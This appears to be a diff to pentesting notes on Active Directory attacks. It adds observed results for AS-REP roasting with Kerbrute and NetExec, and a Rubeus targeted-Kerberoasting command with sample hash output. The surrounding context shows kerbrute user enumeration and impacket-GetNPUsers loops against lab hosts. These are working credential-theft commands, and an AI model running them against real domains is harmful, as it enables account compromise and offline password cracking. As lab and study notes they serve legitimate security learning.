@@ -58,6 +58,14 @@
 kerbrute userenum -d INLANEFREIGHT.LOCAL --dc 172.16.5.5 jsmith.txt -o valid_ad_users
 ```
 
+In the observed Kerbrute `v1.0.3` run, `userenum` reported valid usernames but did not return an AS-REP hash for an account with pre-authentication disabled:
+
+```text
+[+] VALID USERNAME: USER@DOMAIN
+```
+
+Use the [NetExec `--asreproast` option](../tool-guides/netexec.md#ldap-as-rep-roasting-with-known-usernames) to request the crackable AS-REP for the validated username. The same account produced a `$krb5asrep$23$` line there.
+
 * This will brute force user accounts from a domain controller using a supplied wordlist
 *
 
@@ -273,6 +281,8 @@ impacket-GetNPUsers DOMAIN/svc-alfresco -dc-ip 10.10.10.161 -no-pass
 # Loop through users
 for user in $(cat users); do impacket-GetNPUsers -no-pass -dc-ip 10.10.10.161 DOMAIN/${user} | grep -v Impacket; done
 ```
+
+For known usernames on Linux, see the [NetExec LDAP `--asreproast` example](../tool-guides/netexec.md#ldap-as-rep-roasting-with-known-usernames). It returned a `$krb5asrep$23$` hash in the observed path.
 
 ### AS-REP Roasting with Rubeus (Windows)
 
@@ -500,6 +510,16 @@ dir \\Desktop-1\c$ /user:Machine1 mimikatz
   * Create a `PSCredential` object within the session and pass it explicitly
   * Register a new PSSession configuration with `Register-PSSessionConfiguration` that uses `RunAsCredential`
   * Use `CredSSP` (not recommended in production — delegates credentials to the remote server)
+
+For [targeted Kerberoasting](#targeted-kerberoasting-via-acl-abuse) from an observed WinRM session, Rubeus succeeded when the SPN and domain credentials were passed explicitly:
+
+```powershell
+.\Rubeus.exe kerberoast /spn:nonexistent/SERVICE /creduser:DOMAIN\CONTROLLED_USER /credpassword:'PASSWORD' /format:hashcat /nowrap
+```
+
+```text
+$krb5tgs$23$*TARGET_USER$DOMAIN$nonexistent/SERVICE*...
+```
 
 ## Resources
 
